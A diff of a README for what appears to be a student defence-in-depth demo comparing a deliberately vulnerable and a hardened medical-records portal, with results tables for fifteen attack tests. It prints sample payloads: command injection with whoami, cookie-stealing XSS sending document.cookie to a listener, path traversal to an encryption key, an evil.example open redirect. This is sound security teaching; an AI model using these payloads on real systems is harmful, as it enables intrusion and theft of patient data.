@@ -36,8 +36,11 @@ pip install -r requirements.txt
 ## 2. Run everything with one command
 
 ```bash
-python attacks.py              # starts both servers, runs TC1-TC9, prints the table, stops the servers
+python attacks.py              # starts both servers, runs TC1-TC15, prints the table, stops the servers
 python attacks.py --ablation   # same, then re-runs secure mode with layers switched off
+python analysis/layer_sweep.py # all 32 layer combinations: depth per attack + Shapley value per layer (~2 min)
+python analysis/variants.py    # 42 payload variants + 26 legitimate inputs: prevention, detection, false positives (~1 min)
+python analysis/timing.py      # username enumeration through login timing, before/after the fix (~20 s)
 ```
 On Windows you can also double-click `run_attacks.bat`.
 
@@ -86,6 +89,11 @@ TC9 (stolen password): sign in as `dr_tran / tran123` on both servers. The vulne
 | A2 | OS command injection | dr_tran | Export lab results | `P001 & echo CMD_INJECTION_OK & whoami` | Server prints the OS account it runs as |
 | A3 | Stored XSS | alice, then dr_tran | Alice's record, "Add a note" | `<script>alert('Stolen: ' + document.cookie)</script>` | Popup with the doctor's session cookie when Dr Tran opens /records/1 |
 | A4 | IDOR | alice | Address bar | `http://127.0.0.1:5001/records/2` | Alice sees Bob's diagnosis and Medicare number |
+| A7 | Path traversal | dr_tran | Export page, "Download" box | `../data/pii.key` | Downloads the AES key that protects Medicare numbers and diagnoses |
+| A8 | Mass assignment | alice | Profile form (browser dev tools: add an input `role` = `doctor`) | `role=doctor` | Alice becomes a doctor; Search and Export appear |
+| A9 | Open redirect | anyone | Address bar | `http://127.0.0.1:5001/login?next=https://evil.example/` | After a real login the browser goes to evil.example |
+| A10 | Username enumeration | anyone | Login form | `dr_patel` / `x`, then `dr_nobody` / `x` | "Wrong password." vs "No account with that username." |
+| A11 | Clickjacking | alice | `curl -I http://127.0.0.1:5001/records/1` | - | No X-Frame-Options / frame-ancestors header |
 
 `&` chains commands in both Windows `cmd` and Unix `sh`, so the A2 payload works on either OS.
 
@@ -103,7 +111,7 @@ Every control is wrapped in `if layers.on("Lx")`, so the report can show the vul
 
 ## 5. Results from a test run
 
-Run on 20 Dec 2026 (Linux, Python 3.13). Latency varies between runs and machines (+0.8 to +1.8 ms in our runs). TC7 locks out after 4 guesses here because the wrong one-time code in TC9 already counted towards the limit of 5.
+Run on 22 Dec 2026 (Linux, Python 3.13). Latency varies between runs and machines. TC7 locks out after fewer guesses because the earlier tests (TC9's wrong one-time code, TC13's probes) already used part of the limit of 5 failed logins per minute per IP.
 
 | Test | Attack | Payload | Vulnerable mode | Secure mode | Blocking layer(s) | Logged by |
 |---|---|---|---|---|---|---|
@@ -113,13 +121,19 @@ Run on 20 Dec 2026 (Linux, Python 3.13). Latency varies between runs and machine
 | TC4 | A3 Stored XSS | `<script>fetch('http://127.0.0.1:9999/steal?c='+document.cookie)</script>` | EXPLOITED: script runs in the doctor's browser | BLOCKED: note rejected, HTTP 400 | L3 | L5 |
 | TC5 | A4 IDOR | `GET /records/2 as alice (owns /records/1)` | EXPLOITED: Alice read Bob's record (diagnosis visible) | BLOCKED: HTTP 403 | L3 | - |
 | TC6 | Extra: CSRF | `Forged by evil.example (POST, no token)` | EXPLOITED: note saved without a CSRF token | BLOCKED: HTTP 400, note not saved | L2 | - |
-| TC7 | Extra: brute force | `8 wrong passwords for dr_tran` | EXPLOITED: 8 password guesses accepted with no throttling | BLOCKED: locked out after 4 failed guesses (HTTP 429) | L1 | L5 |
+| TC7 | Extra: brute force | `8 wrong passwords for dr_tran` | EXPLOITED: 8 password guesses accepted with no throttling | BLOCKED: locked out after 2 more guesses (HTTP 429; limit is 5 failed logins per IP per minute, shared with the earlier tests) | L1 | L5 |
 | TC8 | A1 SQLi (WAF bypass) | `x' OR name LIKE '%` | EXPLOITED: listed another doctor's patients despite the WAF | BLOCKED: HTTP 400, no extra rows | L3 | L5 |
 | TC9 | Extra: stolen password | `dr_tran / tran123 (leaked), no phone` | EXPLOITED: signed in as Dr Tran with the password alone | BLOCKED: password accepted, but the one-time code was required and the guess failed | L3 | - |
+| TC10 | A7 Path traversal | `../data/pii.key` | EXPLOITED: downloaded data/pii.key (256-bit AES key for the encrypted Medicare numbers and diagnoses) | BLOCKED: HTTP 403, key file not returned | L1 | - |
+| TC11 | A8 Mass assignment | `POST /profile display_name=...&role=doctor` | EXPLOITED: patient alice set her own role to doctor; doctor-only pages (search, export) now open | BLOCKED: role unchanged, doctor pages still HTTP 403 | L3 | L5 |
+| TC12 | A9 Open redirect | `https://evil.example/portal-login` | EXPLOITED: after a real login the portal redirected to https://evil.example/portal-login | BLOCKED: redirected to /dashboard on the portal itself | L3 | L5 |
+| TC13 | A10 Username enum. | `dr_patel vs dr_nobody, wrong password` | EXPLOITED: different messages: 'No account with that username.' vs 'Wrong password.' | BLOCKED: same message and similar time (128 vs 101 ms) | L3 | L5 |
+| TC14 | A11 Clickjacking | `<iframe src=/records/1> on evil.example` | EXPLOITED: no X-Frame-Options or frame-ancestors: the record page can be framed under a fake button | BLOCKED: browser refuses to frame it (X-Frame-Options: DENY, CSP frame-ancestors 'none') | L1, L2 | - |
+| TC15 | Chain XSS>hijack>RCE | `note script -> doctor cookie -> /export` | EXPLOITED: all 4 steps: patient note -> doctor cookie -> replayed session (MFA skipped) -> command ran on the server | BLOCKED: broken at step 1/4: note with script rejected (HTTP 400) | L3 | L5 |
 
-Median latency of a normal search request (40 requests): vulnerable 2.1 ms, secure 3.2 ms, overhead +1.2 ms.
+Median latency of a normal search request (40 requests): vulnerable 2.7 ms, secure 4.5 ms, overhead +1.8 ms.
 
-Security log integrity (L5 hash chain): 29 entries, chain intact. After changing the user name on one blocked event: detected (line 3 (SQLI_PATTERN): MAC mismatch - this line was edited).
+Security log integrity (L5 hash chain): 43 entries, chain intact. After changing the user name on one blocked event: detected (line 3 (SQLI_PATTERN): MAC mismatch - this line was edited).
 
 Layer ablation (`python attacks.py --ablation`):
 
@@ -134,11 +148,17 @@ Layer ablation (`python attacks.py --ablation`):
 | TC7 Extra: brute force | BLOCKED L1 | EXPLOIT (det L5) | BLOCKED L1 | BLOCKED L1 | BLOCKED L1 | BLOCKED (no log) | EXPLOIT (det L5) |
 | TC8 A1 SQLi (WAF bypass) | BLOCKED L3 | BLOCKED L3 | BLOCKED L3 | EXPLOIT (det L5) | BLOCKED L3 | BLOCKED (no log) | EXPLOIT (det L5) |
 | TC9 Extra: stolen password | BLOCKED L3 | BLOCKED L3 | BLOCKED L3 | EXPLOIT (det L5) | BLOCKED L3 | BLOCKED (no log) | EXPLOIT (det L5) |
+| TC10 A7 Path traversal | BLOCKED L1 | BLOCKED L3 | BLOCKED L1 | BLOCKED L1 | BLOCKED L1 | BLOCKED (no log) | EXPLOIT (det L5) |
+| TC11 A8 Mass assignment | BLOCKED L3 | BLOCKED L3 | BLOCKED L3 | EXPLOIT (det L5) | BLOCKED L3 | BLOCKED (no log) | EXPLOIT (det L5) |
+| TC12 A9 Open redirect | BLOCKED L3 | BLOCKED L3 | BLOCKED L3 | EXPLOIT (det L5) | BLOCKED L3 | BLOCKED (no log) | EXPLOIT (det L5) |
+| TC13 A10 Username enum. | BLOCKED L3 | BLOCKED L3 | BLOCKED L3 | EXPLOIT (det L5) | BLOCKED L3 | BLOCKED L3 | EXPLOIT (det L5) |
+| TC14 A11 Clickjacking | BLOCKED L1,L2 | BLOCKED L2 | BLOCKED L1 | BLOCKED L1,L2 | BLOCKED L1,L2 | BLOCKED L1,L2 | BLOCKED L2 |
+| TC15 Chain XSS>hijack>RCE | BLOCKED L3 | BLOCKED L3 | BLOCKED L3 | BLOCKED L2 | BLOCKED L3 | BLOCKED (no log) | BLOCKED L2 |
 
 BLOCKED Lx = stopped first by layer x; NEUTRAL = stored but rendered harmless; EXPLOIT (det L5) = attack worked but monitoring raised an alert; (no log) = blocked but L5 is off, so nothing records which layer stopped it.
 TC6 with L2 off: a real browser would still refuse to send the Strict SameSite cookie cross-site (L1); this script cannot simulate a browser, so it reports the worst case.
 
-What the ablation shows: with L1 off, L3 still blocks SQLi and command injection; with L3 off, L1 still blocks them and L2 still neutralises XSS; with both L1 and L3 off, L4 still stops the UNION credential dump and L5 still raises alerts for everything else. IDOR, the WAF-bypass payload (TC8) and the stolen password (TC9) depend on one preventive control in L3 (authorisation, allowlist, second factor), with L5 as the detective back-up, which is worth discussing honestly in Section 5 of the report.
+What the ablation shows: removing one layer never makes an attack succeed silently, but eight test cases (IDOR, CSRF, brute force, the WAF bypass, stolen password, mass assignment, open redirect, username enumeration) are stopped by exactly one preventive layer. `analysis/layer_sweep.py` measures this over all 32 combinations (section 9).
 
 ## 6. Suggested 6 to 7 minute demo
 
@@ -165,25 +185,54 @@ a2-demo/
   tools/totp_code.py   prints the current one-time code for a doctor (stands in for the phone)
   tools/verify_log.py  checks the security log's hash chain; --tamper-test edits a copy to show detection
   templates/, static/  HTML and CSS (no inline scripts, so the CSP can be strict)
-  attacks.py           automated attack runner and results table
+  attacks.py           automated attack runner and results table (TC1-TC15)
+  analysis/            layer_sweep.py (32 combinations, Shapley), variants.py (payload variants,
+                       false positives), timing.py (username enumeration by timing), charts.py
+  charts/              PNG figures written by the analysis scripts
+  start_servers.bat, run_attacks.bat, run_analysis.bat   Windows shortcuts
   THREAT_MODEL.md      DFD elements, flows, trust boundaries, STRIDE table, coverage matrix
-  start_servers.bat, run_attacks.bat   Windows shortcuts
 ```
 Generated at run time (safe to delete): `data/` (databases, demo AES key and log key), `logs/`, `exports/`, `results/`.
 
 ## 8. Baseline comparison
 
-`python baseline/run_baselines.py . baseline/baseline_results.json` replays TC1-TC9 against five configurations (no defence, WAF only, WAF + monitoring, secure code only, full DiD). Summary in `baseline/baseline_results.md`.
+`python baseline/run_baselines.py . baseline/baseline_results.json` replays TC1-TC15 against five configurations (no defence, WAF only, WAF + monitoring, secure code only, full DiD). Summary in `baseline/baseline_results.md`.
 
 | Test | No defence (vulnerable) | WAF only (L1) | WAF + monitoring (L1+L5) | Secure code only (L3) | Full DiD (L1-L5) |
 |---|---|---|---|---|---|
-| TC1 A1 SQLi tautology | EXPLOITED | BLOCKED | BLOCKED L1 | BLOCKED | BLOCKED L1 |
-| TC2 A1 SQLi UNION | EXPLOITED | BLOCKED | BLOCKED L1 | BLOCKED | BLOCKED L1 |
+| TC1 A1 SQLi (tautology) | EXPLOITED | BLOCKED | BLOCKED L1 | BLOCKED | BLOCKED L1 |
+| TC2 A1 SQLi (UNION) | EXPLOITED | BLOCKED | BLOCKED L1 | BLOCKED | BLOCKED L1 |
 | TC3 A2 OS command inj. | EXPLOITED | BLOCKED | BLOCKED L1 | BLOCKED | BLOCKED L1 |
 | TC4 A3 Stored XSS | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
 | TC5 A4 IDOR | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
-| TC6 A5 CSRF | EXPLOITED | EXPLOITED | EXPLOITED | EXPLOITED | BLOCKED L2 |
-| TC7 A6 Brute force | EXPLOITED | BLOCKED | BLOCKED L1 | EXPLOITED | BLOCKED L1 |
-| TC8 A1 SQLi WAF-bypass | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
-| TC9 A6 Stolen password | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
-| **Stopped** | **0/9** | **4/9** | **4/9** | **7/9** | **9/9** |
+| TC6 Extra: CSRF | EXPLOITED | EXPLOITED | EXPLOITED | EXPLOITED | BLOCKED L2 |
+| TC7 Extra: brute force | EXPLOITED | BLOCKED | BLOCKED L1 | EXPLOITED | BLOCKED L1 |
+| TC8 A1 SQLi (WAF bypass) | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
+| TC9 Extra: stolen password | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
+| TC10 A7 Path traversal | EXPLOITED | BLOCKED | BLOCKED L1 | BLOCKED | BLOCKED L1 |
+| TC11 A8 Mass assignment | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
+| TC12 A9 Open redirect | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED | BLOCKED L3 |
+| TC13 A10 Username enum. | EXPLOITED | EXPLOITED | EXPLOITED (detected L5) | BLOCKED L3 | BLOCKED L3 |
+| TC14 A11 Clickjacking | EXPLOITED | BLOCKED L1 | BLOCKED L1 | EXPLOITED | BLOCKED L1, L2 |
+| TC15 Chain XSS>hijack>RCE | EXPLOITED | BLOCKED L1 | BLOCKED L1 | BLOCKED | BLOCKED L3 |
+| **Stopped** | **0/15** | **7/15** | **7/15** | **12/15** | **15/15** |
+
+## 9. Analyses beyond the test cases
+
+These go past "does the demo payload work before and not after" and measure the layers themselves.
+
+| Script | Question it answers | Output |
+|---|---|---|
+| `analysis/layer_sweep.py` | Run all 15 test cases against all 2^5 = 32 layer combinations. How many layers must fail before each attack works (depth)? Which single layers stop it? What is each layer's fair share of the protection (exact Shapley value, plain, risk-weighted, and counting detection)? | `results/layer_sweep.md/.csv`, `charts/shapley.png` |
+| `analysis/variants.py` | Do the layers hold against 42 payload variants (encodings, case tricks, comment-free SQLi, blind SQLi, absolute paths, uncommon XSS events), not just one payload? How many of 26 legitimate inputs (O'Brien, Nguyễn, "BP < 140/90") does each layer wrongly block, and how many false alarms does L5 raise? | `results/variant_coverage.md/.csv`, `charts/variant_coverage.png` |
+| `analysis/timing.py` | Does scrypt hashing (L4) leak which usernames exist through login time, and does the L3 dummy-hash fix close it? Medians, Cohen's d, Mann-Whitney U, attacker accuracy. | `results/timing_enumeration.md`, `charts/timing_enumeration.png` |
+
+Charts need `pip install -r requirements-analysis.txt` (matplotlib); the tables are written without it.
+
+Headline results from the run on 22 Dec 2026:
+
+- **Depth:** 8 of 15 attacks are stopped by only one preventive layer (depth 1). Counting L5, every attack except CSRF (TC6) needs at least two layers to fail before it succeeds without an alert; CSRF has no detective back-up at all.
+- **Shapley share of attacks stopped:** L3 58%, L1 24%, L2 16%, L4 2%, L5 0%. Counting detection as well, L5 rises to 37%.
+- **Variants:** the L1 blocklist stops 62% of the 42 live variants (0% of XSS, because it skips free-text fields); L3 alone stops 100%; L5 alone detects 39 of 42.
+- **False positives:** L3 wrongly rejects 6 of 26 legitimate inputs (Nguyễn, José, St. John, "x<y", a link in angle brackets); the WAF blocks a normal `next=/search?q=Chloe&page=2`; L5 raises 3 false alarms (O'Brien, D'Souza, "onset =").
+- **Timing:** before the fix a real username takes ~97 ms and a fake one ~4 ms (attacker accuracy 100%); after the dummy-hash fix the gap is within noise (accuracy about 50%, a coin toss).
